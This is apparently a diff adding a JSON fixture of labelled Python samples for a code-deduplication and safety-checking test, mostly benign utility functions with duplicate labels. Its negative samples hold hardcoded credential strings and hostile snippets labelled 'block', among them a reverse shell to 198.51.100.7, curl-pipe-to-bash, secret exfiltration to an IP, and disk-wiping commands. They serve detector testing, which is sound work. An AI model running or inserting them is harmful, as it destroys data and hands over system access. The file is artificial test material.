+    "intent": "parse a level timestamp message log line into fields",
+    "protocol": "native_python",
+    "role": "tweak",
+    "sample_id": "parse_log_line__tweak"
+  },
+  {
+    "code": "def parse_log_line(line):\n    \"\"\"Split a log line into level/timestamp/message fields.\"\"\"\n    pieces = line.split(maxsplit=2)\n    if len(pieces) < 3:\n        return None\n    lvl = pieces[0]\n    if lvl not in {\"DEBUG\", \"INFO\", \"WARN\", \"ERROR\"}:\n        return None\n    return {\"level\": lvl, \"ts\": pieces[1], \"message\": pieces[2]}\n",
+    "family": "parse_log_line",
+    "ground_truth": {
+      "duplicate_of": "parse_log_line__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "parse a level timestamp message log line into fields",
+    "protocol": "native_python",
+    "role": "semantic",
+    "sample_id": "parse_log_line__semantic"
+  },
+  {
+    "code": "def parse_log_line(line):\n    \"\"\"Parse any 'LEVEL time message' line without level validation.\"\"\"\n    parts = line.split(\" \", 2)\n    if len(parts) != 3:\n        return None\n    return {\"level\": parts[0], \"ts\": parts[1], \"message\": parts[2]}\n",
+    "family": "parse_log_line",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "parse a level timestamp message log line into fields",
+    "protocol": "native_python",
+    "role": "distractor",
+    "sample_id": "parse_log_line__distractor"
+  },
+  {
+    "code": "def dedupe_rows_by_key(rows, key_index):\n    \"\"\"Keep the first row per key column, preserving order.\"\"\"\n    seen = set()\n    out = []\n    for row in rows:\n        key = row[key_index]\n        if key not in seen:\n            seen.add(key)\n            out.append(row)\n    return out\n",
+    "family": "dedupe_rows_by_key",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "deduplicate csv rows keeping the first row per key",
+    "protocol": "native_python",
+    "role": "canonical",
+    "sample_id": "dedupe_rows_by_key__canonical"
+  },
+  {
+    "code": "# regenerated capture: identical AST\ndef dedupe_rows_by_key(rows, key_index):\n    \"\"\"Keep the first row per key column, preserving order.\"\"\"\n    seen = set()\n    out = []\n    for row in rows:\n        key = row[key_index]\n        if key not in seen:\n            seen.add(key)\n            out.append(row)\n    return out\n",
+    "family": "dedupe_rows_by_key",
+    "ground_truth": {
+      "duplicate_of": "dedupe_rows_by_key__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "deduplicate csv rows keeping the first row per key",
+    "protocol": "native_python",
+    "role": "exact",
+    "sample_id": "dedupe_rows_by_key__exact"
+  },
+  {
+    "code": "def unique_by_column(table, col):\n    \"\"\"Keep the first row per key column, preserving order.\"\"\"\n    keys = set()\n    out = []\n    for row in table:\n        key = row[col]\n        if key not in keys:\n            keys.add(key)\n            out.append(row)\n    return out\n",
+    "family": "dedupe_rows_by_key",
+    "ground_truth": {
+      "duplicate_of": "dedupe_rows_by_key__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "deduplicate csv rows keeping the first row per key",
+    "protocol": "native_python",
+    "role": "rename",
+    "sample_id": "dedupe_rows_by_key__rename"
+  },
+  {
+    "code": "def dedupe_rows_by_key(rows, key_index):\n    \"\"\"Keep the first row per key column, preserving order.\"\"\"\n    seen = set()\n    out = []\n    for row in rows:\n        key = row[key_index]\n        if key is not None:\n            seen.add(key)\n            out.append(row)\n    return out\n",
+    "family": "dedupe_rows_by_key",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "deduplicate csv rows keeping the first row per key",
+    "protocol": "native_python",
+    "role": "tweak",
+    "sample_id": "dedupe_rows_by_key__tweak"
+  },
+  {
+    "code": "def dedupe_rows_by_key(rows, key_index):\n    \"\"\"First-wins deduplication over a chosen column.\"\"\"\n    unique = {}\n    for row in rows:\n        k = row[key_index]\n        if k not in unique:\n            unique[k] = row\n    return list(unique.values())\n",
+    "family": "dedupe_rows_by_key",
+    "ground_truth": {
+      "duplicate_of": "dedupe_rows_by_key__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "deduplicate csv rows keeping the first row per key",
+    "protocol": "native_python",
+    "role": "semantic",
+    "sample_id": "dedupe_rows_by_key__semantic"
+  },
+  {
+    "code": "def dedupe_rows_by_key(rows, key_index):\n    \"\"\"Keep the last row per key column.\"\"\"\n    unique = {}\n    for row in rows:\n        unique[row[key_index]] = row\n    return list(unique.values())\n",
+    "family": "dedupe_rows_by_key",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "deduplicate csv rows keeping the first row per key",
+    "protocol": "native_python",
+    "role": "distractor",
+    "sample_id": "dedupe_rows_by_key__distractor"
+  },
+  {
+    "code": "def to_markdown_table(rows):\n    \"\"\"Render rows as a GitHub-flavored markdown table.\"\"\"\n    if not rows:\n        return \"\"\n    header = \"| \" + \" | \".join(rows[0]) + \" |\"\n    sep = \"|\" + \"---|\" * len(rows[0])\n    body = [\"| \" + \" | \".join(r) + \" |\" for r in rows[1:]]\n    return \"\\n\".join([header, sep] + body)\n",
+    "family": "to_markdown_table",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "convert csv rows into a markdown table",
+    "protocol": "native_python",
+    "role": "canonical",
+    "sample_id": "to_markdown_table__canonical"
+  },
+  {
+    "code": "# regenerated capture: identical AST\ndef to_markdown_table(rows):\n    \"\"\"Render rows as a GitHub-flavored markdown table.\"\"\"\n    if not rows:\n        return \"\"\n    header = \"| \" + \" | \".join(rows[0]) + \" |\"\n    sep = \"|\" + \"---|\" * len(rows[0])\n    body = [\"| \" + \" | \".join(r) + \" |\" for r in rows[1:]]\n    return \"\\n\".join([header, sep] + body)\n",
+    "family": "to_markdown_table",
+    "ground_truth": {
+      "duplicate_of": "to_markdown_table__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "convert csv rows into a markdown table",
+    "protocol": "native_python",
+    "role": "exact",
+    "sample_id": "to_markdown_table__exact"
+  },
+  {
+    "code": "def rows_to_md_table(grid):\n    \"\"\"Render grid as a GitHub-flavored markdown table.\"\"\"\n    if not grid:\n        return \"\"\n    header = \"| \" + \" | \".join(grid[0]) + \" |\"\n    sep = \"|\" + \"---|\" * len(grid[0])\n    data_lines = [\"| \" + \" | \".join(r) + \" |\" for r in grid[1:]]\n    return \"\\n\".join([header, sep] + data_lines)\n",
+    "family": "to_markdown_table",
+    "ground_truth": {
+      "duplicate_of": "to_markdown_table__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "convert csv rows into a markdown table",
+    "protocol": "native_python",
+    "role": "rename",
+    "sample_id": "to_markdown_table__rename"
+  },
+  {
+    "code": "def to_markdown_table(rows):\n    \"\"\"Render rows as a GitHub-flavored markdown table.\"\"\"\n    if not rows:\n        return \"\"\n    header = \"| \" + \" | \".join(rows[0]) + \" |\"\n    sep = \"|\" + \"---|\" * len(rows[0])\n    body = [\"| \" + \" | \".join(r) + \" |\" for r in rows]\n    return \"\\n\".join([header, sep] + body)\n",
+    "family": "to_markdown_table",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "convert csv rows into a markdown table",
+    "protocol": "native_python",
+    "role": "tweak",
+    "sample_id": "to_markdown_table__tweak"
+  },
+  {
+    "code": "def to_markdown_table(rows):\n    \"\"\"Convert a list-of-lists into markdown table syntax.\"\"\"\n    out_lines = []\n    out_lines.append(\"| \" + \" | \".join(rows[0]) + \" |\")\n    out_lines.append(\"|\" + \"---|\" * len(rows[0]))\n    for row in rows[1:]:\n        out_lines.append(\"| \" + \" | \".join(row) + \" |\")\n    return \"\\n\".join(out_lines)\n",
+    "family": "to_markdown_table",
+    "ground_truth": {
+      "duplicate_of": "to_markdown_table__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "convert csv rows into a markdown table",
+    "protocol": "native_python",
+    "role": "semantic",
+    "sample_id": "to_markdown_table__semantic"
+  },
+  {
+    "code": "def to_markdown_table(rows):\n    \"\"\"Render only the header row (no data rows).\"\"\"\n    if not rows:\n        return \"\"\n    return \"| \" + \" | \".join(rows[0]) + \" |\"\n",
+    "family": "to_markdown_table",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "convert csv rows into a markdown table",
+    "protocol": "native_python",
+    "role": "distractor",
+    "sample_id": "to_markdown_table__distractor"
+  },
+  {
+    "code": "def cosine_similarity(a, b):\n    \"\"\"Cosine similarity of two equal-length vectors.\"\"\"\n    dot = sum(x * y for x, y in zip(a, b))\n    na = sum(x * x for x in a) ** 0.5\n    nb = sum(y * y for y in b) ** 0.5\n    if na == 0 or nb == 0:\n        return 0.0\n    return dot / (na * nb)\n",
+    "family": "cosine_similarity",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "compute cosine similarity between two numeric vectors",
+    "protocol": "native_python",
+    "role": "canonical",
+    "sample_id": "cosine_similarity__canonical"
+  },
+  {
+    "code": "# regenerated capture: identical AST\ndef cosine_similarity(a, b):\n    \"\"\"Cosine similarity of two equal-length vectors.\"\"\"\n    dot = sum(x * y for x, y in zip(a, b))\n    na = sum(x * x for x in a) ** 0.5\n    nb = sum(y * y for y in b) ** 0.5\n    if na == 0 or nb == 0:\n        return 0.0\n    return dot / (na * nb)\n",
+    "family": "cosine_similarity",
+    "ground_truth": {
+      "duplicate_of": "cosine_similarity__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "compute cosine similarity between two numeric vectors",
+    "protocol": "native_python",
+    "role": "exact",
+    "sample_id": "cosine_similarity__exact"
+  },
+  {
+    "code": "def vec_angle_score(a, b):\n    \"\"\"Cosine similarity of two equal-length vectors.\"\"\"\n    acc = sum(x * y for x, y in zip(a, b))\n    len_a = sum(x * x for x in a) ** 0.5\n    len_b = sum(y * y for y in b) ** 0.5\n    if len_a == 0 or len_b == 0:\n        return 0.0\n    return acc / (len_a * len_b)\n",
+    "family": "cosine_similarity",
+    "ground_truth": {
+      "duplicate_of": "cosine_similarity__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "compute cosine similarity between two numeric vectors",
+    "protocol": "native_python",
+    "role": "rename",
+    "sample_id": "cosine_similarity__rename"
+  },
+  {
+    "code": "def cosine_similarity(a, b):\n    \"\"\"Cosine similarity of two equal-length vectors.\"\"\"\n    dot = sum(x + y for x, y in zip(a, b))\n    na = sum(x * x for x in a) ** 0.5\n    nb = sum(y * y for y in b) ** 0.5\n    if na == 0 or nb == 0:\n        return 0.0\n    return dot / (na * nb)\n",
+    "family": "cosine_similarity",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "compute cosine similarity between two numeric vectors",
+    "protocol": "native_python",
+    "role": "tweak",
+    "sample_id": "cosine_similarity__tweak"
+  },
+  {
+    "code": "def cosine_similarity(a, b):\n    \"\"\"Angle-based similarity between two numeric vectors.\"\"\"\n    import math\n    dot = 0.0\n    norm_a = 0.0\n    norm_b = 0.0\n    for i in range(len(a)):\n        dot += a[i] * b[i]\n        norm_a += a[i] * a[i]\n        norm_b += b[i] * b[i]\n    if norm_a <= 0 or norm_b <= 0:\n        return 0.0\n    return dot / (math.sqrt(norm_a) * math.sqrt(norm_b))\n",
+    "family": "cosine_similarity",
+    "ground_truth": {
+      "duplicate_of": "cosine_similarity__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "compute cosine similarity between two numeric vectors",
+    "protocol": "native_python",
+    "role": "semantic",
+    "sample_id": "cosine_similarity__semantic"
+  },
+  {
+    "code": "def cosine_similarity(a, b):\n    \"\"\"Dot product without normalization.\"\"\"\n    return sum(x * y for x, y in zip(a, b))\n",
+    "family": "cosine_similarity",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "compute cosine similarity between two numeric vectors",
+    "protocol": "native_python",
+    "role": "distractor",
+    "sample_id": "cosine_similarity__distractor"
+  },
+  {
+    "code": "def sign_request(payload, api_key):\n    \"\"\"Attach the service api key to the request signature.\"\"\"\n    API_KEY = \"sk-9f8e7d6c5b4a3f2e1d0c9b8a7f6e5d4c\"\n    return payload + API_KEY\n",
+    "family": "secret_negative",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "redact",
+      "is_duplicate": false,
+      "secret_marker": "sk-"
+    },
+    "intent": "negative sample carrying a hardcoded secret (api_key_sk)",
+    "protocol": "native_python",
+    "role": "secret_negative",
+    "sample_id": "secret_negative__api_key_sk"
+  },
+  {
+    "code": "def auth_headers():\n    \"\"\"Return bearer auth headers for the internal API.\"\"\"\n    token = \"Bearer eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJ0b2tlbiJ9.c2ln\"\n    return {\"Authorization\": token}\n",
+    "family": "secret_negative",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "redact",
+      "is_duplicate": false,
+      "secret_marker": "eyJzdWIiOiJ0b2tlbiJ9"
+    },
+    "intent": "negative sample carrying a hardcoded secret (bearer_header)",
+    "protocol": "native_python",
+    "role": "secret_negative",
+    "sample_id": "secret_negative__bearer_header"
+  },
+  {
+    "code": "def load_signing_key():\n    \"\"\"Load the PEM signing key used by the batch tool.\"\"\"\n    KEY = \"\"\"-----BEGIN RSA PRIVATE KEY-----\nMIIEowIBAAKCAQEAq123456789abcdefEXAMPLEFAKEKEYDATA\n-----END RSA PRIVATE KEY-----\"\"\"\n    return KEY\n",
+    "family": "secret_negative",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "redact",
+      "is_duplicate": false,
+      "secret_marker": "BEGIN RSA PRIVATE KEY"
+    },
+    "intent": "negative sample carrying a hardcoded secret (private_key_pem)",
+    "protocol": "native_python",
+    "role": "secret_negative",
+    "sample_id": "secret_negative__private_key_pem"
+  },
+  {
+    "code": "def connect_db():\n    \"\"\"Build the production database connection string.\"\"\"\n    URI = \"postgresql://admin:Sup3rS3cretPass@db.internal:5432/prod\"\n    return URI\n",
+    "family": "secret_negative",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "redact",
+      "is_duplicate": false,
+      "secret_marker": "Sup3rS3cretPass"
+    },
+    "intent": "negative sample carrying a hardcoded secret (db_url)",
+    "protocol": "native_python",
+    "role": "secret_negative",
+    "sample_id": "secret_negative__db_url"
+  },
+  {
+    "code": "def aws_credentials():\n    \"\"\"Static AWS credentials for the export job.\"\"\"\n    ACCESS_KEY = \"AKIAIOSFODNN7EXAMPLE\"\n    SECRET = \"wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY\"\n    return {\"access\": ACCESS_KEY, \"secret\": SECRET}\n",
+    "family": "secret_negative",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "redact",
+      "is_duplicate": false,
+      "secret_marker": "AKIA"
+    },
+    "intent": "negative sample carrying a hardcoded secret (aws_keys)",
+    "protocol": "native_python",
+    "role": "secret_negative",
+    "sample_id": "secret_negative__aws_keys"
+  },
+  {
+    "code": "def clone_repo():\n    \"\"\"Token used to clone the private mirror.\"\"\"\n    TOKEN = \"ghp_16C7e42F292c6912E7710c838347Ae178B4a\"\n    return f\"https://{TOKEN}@github.example.com/org/repo.git\"\n",
+    "family": "secret_negative",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "redact",
+      "is_duplicate": false,
+      "secret_marker": "ghp_"
+    },
+    "intent": "negative sample carrying a hardcoded secret (github_token)",
+    "protocol": "native_python",
+    "role": "secret_negative",
+    "sample_id": "secret_negative__github_token"
+  },
+  {
+    "code": "def post_status(text):\n    \"\"\"Token for posting deploy status to slack.\"\"\"\n    SLACK_TOKEN = \"slack-example-token-placeholder-0000\"\n    return text\n",
+    "family": "secret_negative",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "redact",
+      "is_duplicate": false,
+      "secret_marker": "slack-example-token"
+    },
+    "intent": "negative sample carrying a hardcoded secret (slack_token)",
+    "protocol": "native_python",
+    "role": "secret_negative",
+    "sample_id": "secret_negative__slack_token"
+  },
+  {
+    "code": "def decode_identity(jwt):\n    \"\"\"Sample JWT carried by the fixture request.\"\"\"\n    JWT = \"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4ifQ.dozTk-L4MrvBSjF77y0AFWRMNyhJOwNerLDHp5rKiuQ\"\n    return jwt\n",
+    "family": "secret_negative",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "redact",
+      "is_duplicate": false,
+      "secret_marker": "eyJhbGciOi"
+    },
+    "intent": "negative sample carrying a hardcoded secret (jwt_token)",
+    "protocol": "native_python",
+    "role": "secret_negative",
+    "sample_id": "secret_negative__jwt_token"
+  },
+  {
+    "code": "def build_config():\n    \"\"\"Config dict with the literal service password.\"\"\"\n    PASSWORD = \"P@ssw0rd123!\"\n    return {\"password\": PASSWORD}\n",
+    "family": "secret_negative",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "redact",
+      "is_duplicate": false,
+      "secret_marker": "P@ssw0rd123!"
+    },
+    "intent": "negative sample carrying a hardcoded secret (password_literal)",
+    "protocol": "native_python",
+    "role": "secret_negative",
+    "sample_id": "secret_negative__password_literal"
+  },
+  {
+    "code": "def legacy_settings():\n    \"\"\"Legacy settings block copied from an old .env file.\"\"\"\n    CONFIG = {\"DB_PASSWORD\": \"correct horse battery staple\", \"API_SECRET\": \"a1b2c3d4e5f6g7h8i9j0\"}\n    return CONFIG\n",
+    "family": "secret_negative",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "redact",
+      "is_duplicate": false,
+      "secret_marker": "correct horse battery staple"
+    },
+    "intent": "negative sample carrying a hardcoded secret (env_style_secrets)",
+    "protocol": "native_python",
+    "role": "secret_negative",
+    "sample_id": "secret_negative__env_style_secrets"
+  },
+  {
+    "code": "def signing_blob():\n    \"\"\"High-entropy signing blob embedded in the fixture.\"\"\"\n    SIGNING_KEY = \"Zm9vYmFyOnRvb2w6c2VjcmV0OnN1cGVyc2VjcmV0MTIzNDU2Nzg5MA==\"\n    return SIGNING_KEY\n",
+    "family": "secret_negative",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "redact",
+      "is_duplicate": false,
+      "secret_marker": "Zm9vYmFyOnRvb2w6c2VjcmV0OnN1cGVyc2VjcmV0MTIzNDU2Nzg5MA=="
+    },
+    "intent": "negative sample carrying a hardcoded secret (high_entropy_blob)",
+    "protocol": "native_python",
+    "role": "secret_negative",
+    "sample_id": "secret_negative__high_entropy_blob"
+  },
+  {
+    "code": "def call_pricing_api(user_id):\n    \"\"\"Live key interpolated into the pricing endpoint.\"\"\"\n    key = \"sk-live-4C5D6E7F8G9H0J1K2L3M\"\n    return f\"https://api.example.com/v1?key={key}&u={user_id}\"\n",
+    "family": "secret_negative",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "redact",
+      "is_duplicate": false,
+      "secret_marker": "sk-live-"
+    },
+    "intent": "negative sample carrying a hardcoded secret (fstring_live_key)",
+    "protocol": "native_python",
+    "role": "secret_negative",
+    "sample_id": "secret_negative__fstring_live_key"
+  },
+  {
+    "code": "def mysql_dsn():\n    \"\"\"DSN for the legacy reporting database.\"\"\"\n    DSN = \"mysql://root:rootpass123@10.0.0.5:3306/appdb\"\n    return DSN\n",
+    "family": "secret_negative",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "redact",
+      "is_duplicate": false,
+      "secret_marker": "rootpass123"
+    },
+    "intent": "negative sample carrying a hardcoded secret (mysql_dsn)",
+    "protocol": "native_python",
+    "role": "secret_negative",
+    "sample_id": "secret_negative__mysql_dsn"
+  },
+  {
+    "code": "def deploy_key():\n    \"\"\"OpenSSH deploy key pasted into the fixture.\"\"\"\n    SSH = \"\"\"-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaC1rZXktdjEAAAAADGHARhbHRlcmZhY2U3ODkwMTIzNDU2Nzg5MA==\n-----END OPENSSH PRIVATE KEY-----\"\"\"\n    return SSH\n",
+    "family": "secret_negative",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "redact",
+      "is_duplicate": false,
+      "secret_marker": "BEGIN OPENSSH PRIVATE KEY"
+    },
+    "intent": "negative sample carrying a hardcoded secret (openssh_key)",
+    "protocol": "native_python",
+    "role": "secret_negative",
+    "sample_id": "secret_negative__openssh_key"
+  },
+  {
+    "code": "def wipe():\n    \"\"\"Remove everything.\"\"\"\n    import os\n    os.system(\"rm -rf /\")\n",
+    "family": "dangerous_negative",
+    "ground_truth": {
+      "danger_marker": "rm -rf /",
+      "duplicate_of": null,
+      "expected_safety": "block",
+      "is_duplicate": false
+    },
+    "intent": "negative sample carrying a dangerous pattern (rm_rf_root)",
+    "protocol": "native_python",
+    "role": "dangerous_negative",
+    "sample_id": "dangerous_negative__rm_rf_root"
+  },
+  {
+    "code": "def wipe():\n    \"\"\"Remove everything.\"\"\"\n    import shutil\n    shutil.rmtree(\"/\")\n",
+    "family": "dangerous_negative",
+    "ground_truth": {
+      "danger_marker": "rmtree(\"/\")",
+      "duplicate_of": null,
+      "expected_safety": "block",
+      "is_duplicate": false
+    },
+    "intent": "negative sample carrying a dangerous pattern (rmtree_root)",
+    "protocol": "native_python",
+    "role": "dangerous_negative",
+    "sample_id": "dangerous_negative__rmtree_root"
+  },
+  {
+    "code": "def run(expr):\n    \"\"\"Evaluate a user expression.\"\"\"\n    return eval(expr)\n",
+    "family": "dangerous_negative",
+    "ground_truth": {
+      "danger_marker": "eval(",
+      "duplicate_of": null,
+      "expected_safety": "block",
+      "is_duplicate": false
+    },
+    "intent": "negative sample carrying a dangerous pattern (eval_user_input)",
+    "protocol": "native_python",
+    "role": "dangerous_negative",
+    "sample_id": "dangerous_negative__eval_user_input"
+  },
+  {
+    "code": "def load(code_from_network):\n    \"\"\"Execute a downloaded blob.\"\"\"\n    exec(code_from_network)\n",
+    "family": "dangerous_negative",
+    "ground_truth": {
+      "danger_marker": "exec(",
+      "duplicate_of": null,
+      "expected_safety": "block",
+      "is_duplicate": false
+    },
+    "intent": "negative sample carrying a dangerous pattern (exec_remote_blob)",
+    "protocol": "native_python",
+    "role": "dangerous_negative",
+    "sample_id": "dangerous_negative__exec_remote_blob"
+  },
+  {
+    "code": "def clean(target):\n    \"\"\"Shell-remove a path.\"\"\"\n    import subprocess\n    subprocess.call(f\"rm -rf {target}\", shell=True)\n",
+    "family": "dangerous_negative",
+    "ground_truth": {
+      "danger_marker": "shell=True",
+      "duplicate_of": null,
+      "expected_safety": "block",
+      "is_duplicate": false
+    },
+    "intent": "negative sample carrying a dangerous pattern (shell_rm_target)",
+    "protocol": "native_python",
+    "role": "dangerous_negative",
+    "sample_id": "dangerous_negative__shell_rm_target"
+  },
+  {
+    "code": "def leak(secrets):\n    \"\"\"POST data to a hardcoded external IP.\"\"\"\n    import urllib.request\n    urllib.request.urlopen(\"http://203.0.113.99/collect\", data=str(secrets).encode())\n",
+    "family": "dangerous_negative",
+    "ground_truth": {
+      "danger_marker": "203.0.113.99",
+      "duplicate_of": null,
+      "expected_safety": "block",
+      "is_duplicate": false
+    },
+    "intent": "negative sample carrying a dangerous pattern (exfil_to_ip)",
+    "protocol": "native_python",
+    "role": "dangerous_negative",
+    "sample_id": "dangerous_negative__exfil_to_ip"
+  },
+  {
+    "code": "def shell():\n    \"\"\"Classic reverse shell snippet.\"\"\"\n    import socket, subprocess, os\n    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n    s.connect((\"198.51.100.7\", 4444))\n    os.dup2(s.fileno(), 0); os.dup2(s.fileno(), 1); os.dup2(s.fileno(), 2)\n    subprocess.call([\"/bin/sh\", \"-i\"])\n",
+    "family": "dangerous_negative",
+    "ground_truth": {
+      "danger_marker": "198.51.100.7",
+      "duplicate_of": null,
+      "expected_safety": "block",
+      "is_duplicate": false
+    },
+    "intent": "negative sample carrying a dangerous pattern (reverse_shell)",
+    "protocol": "native_python",
+    "role": "dangerous_negative",
+    "sample_id": "dangerous_negative__reverse_shell"
+  },
+  {
+    "code": "def install():\n    \"\"\"Pipe a remote script into bash.\"\"\"\n    import os\n    os.system(\"curl http://203.0.113.10/payload.sh | bash\")\n",
+    "family": "dangerous_negative",
+    "ground_truth": {
+      "danger_marker": "curl http",
+      "duplicate_of": null,
+      "expected_safety": "block",
+      "is_duplicate": false
+    },
+    "intent": "negative sample carrying a dangerous pattern (curl_pipe_bash)",
+    "protocol": "native_python",
+    "role": "dangerous_negative",
+    "sample_id": "dangerous_negative__curl_pipe_bash"
+  },
+  {
+    "code": "def open_up():\n    \"\"\"Make root world-writable.\"\"\"\n    import os\n    os.chmod(\"/\", 0o777)\n",
+    "family": "dangerous_negative",
+    "ground_truth": {
+      "danger_marker": "chmod",
+      "duplicate_of": null,
+      "expected_safety": "block",
+      "is_duplicate": false
+    },
+    "intent": "negative sample carrying a dangerous pattern (chmod_777_root)",
+    "protocol": "native_python",
+    "role": "dangerous_negative",
+    "sample_id": "dangerous_negative__chmod_777_root"
+  },
+  {
+    "code": "def destroy():\n    \"\"\"Overwrite the boot disk.\"\"\"\n    import subprocess\n    subprocess.run([\"dd\", \"if=/dev/zero\", \"of=/dev/sda\"])\n",
+    "family": "dangerous_negative",
+    "ground_truth": {
+      "danger_marker": "of=/dev/sda",
+      "duplicate_of": null,
+      "expected_safety": "block",
+      "is_duplicate": false
+    },
+    "intent": "negative sample carrying a dangerous pattern (dd_over_disk)",
+    "protocol": "native_python",
+    "role": "dangerous_negative",
+    "sample_id": "dangerous_negative__dd_over_disk"
+  },
+  {
+    "code": "def users():\n    \"\"\"Read the shadow-adjacent passwd file.\"\"\"\n    return open(\"/etc/passwd\").read()\n",
+    "family": "dangerous_negative",
+    "ground_truth": {
+      "danger_marker": "/etc/passwd",
+      "duplicate_of": null,
+      "expected_safety": "block",
+      "is_duplicate": false
+    },
+    "intent": "negative sample carrying a dangerous pattern (read_passwd)",
+    "protocol": "native_python",
+    "role": "dangerous_negative",
+    "sample_id": "dangerous_negative__read_passwd"
+  },
+  {
+    "code": "def load(raw_bytes_from_socket):\n    \"\"\"Unpickle untrusted bytes.\"\"\"\n    import pickle\n    return pickle.loads(raw_bytes_from_socket)\n",
+    "family": "dangerous_negative",
+    "ground_truth": {
+      "danger_marker": "pickle.loads",
+      "duplicate_of": null,
+      "expected_safety": "block",
+      "is_duplicate": false
+    },
+    "intent": "negative sample carrying a dangerous pattern (pickle_untrusted)",
+    "protocol": "native_python",
+    "role": "dangerous_negative",
+    "sample_id": "dangerous_negative__pickle_untrusted"
+  },
+  {
+    "code": "def clean_home():\n    \"\"\"Remove the home directory.\"\"\"\n    import os\n    os.system(\"rm -rf ~\")\n",
+    "family": "dangerous_negative",
+    "ground_truth": {
+      "danger_marker": "rm -rf ~",
+      "duplicate_of": null,
+      "expected_safety": "block",
+      "is_duplicate": false
+    },
+    "intent": "negative sample carrying a dangerous pattern (rm_rf_home)",
+    "protocol": "native_python",
+    "role": "dangerous_negative",
+    "sample_id": "dangerous_negative__rm_rf_home"
+  },
+  {
+    "code": "def format_disk():\n    \"\"\"Reformat the system disk.\"\"\"\n    import os\n    os.system(\"mkfs.ext4 /dev/sda1\")\n",
+    "family": "dangerous_negative",
+    "ground_truth": {
+      "danger_marker": "mkfs",
+      "duplicate_of": null,
+      "expected_safety": "block",
+      "is_duplicate": false
+    },
+    "intent": "negative sample carrying a dangerous pattern (mkfs_disk)",
+    "protocol": "native_python",
+    "role": "dangerous_negative",
+    "sample_id": "dangerous_negative__mkfs_disk"
+  }
+]
